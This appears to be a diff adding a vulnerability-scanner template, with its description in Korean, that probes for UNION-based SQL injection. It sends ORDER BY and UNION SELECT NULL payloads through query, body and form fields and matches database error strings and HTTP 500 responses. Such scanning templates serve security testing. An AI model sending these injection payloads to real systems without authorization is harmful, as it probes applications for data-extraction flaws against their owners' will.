@@ -1,0 +1,46 @@
+id: sqli-union-column-count
+
+info:
+  name: 'UNION-Based SQL Injection — Column Count Detection'
+  severity: 'critical'
+  description: |
+    ORDER BY와 UNION SELECT NULL을 이용해 컬럼 수를 탐지하고
+    UNION 기반 데이터 추출 가능성을 확인.
+
+definition:
+  method: ['GET', 'POST']
+  position: ['query', 'body', 'form_field']
+
+payloads:
+  - "' ORDER BY 1--"
+  - "' ORDER BY 2--"
+  - "' ORDER BY 3--"
+  - "' ORDER BY 10--"
+  - "' ORDER BY 999--"       # 컬럼 수 초과 → 에러 유발
+  - "' UNION SELECT NULL--"
+  - "' UNION SELECT NULL,NULL--"
+  - "' UNION SELECT NULL,NULL,NULL--"
+  - "' UNION SELECT NULL,NULL,NULL,NULL--"
+  - "' UNION ALL SELECT NULL--"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'unknown column'
+      - 'order by'
+      - 'sql syntax'
+      - 'the used select statements have a different number'
+      - 'ora-01789'           # Oracle: query block has incorrect number of result columns
+      - 'each union query must have the same number'
+
+  - type: regex
+    regex:
+      - 'ORDER BY.*[Ee]rror'
+      - 'UNION.*[Ee]rror'
+      - '[Cc]olumn.*[Cc]ount'
+
+  - type: status
+    status:
+      - 500
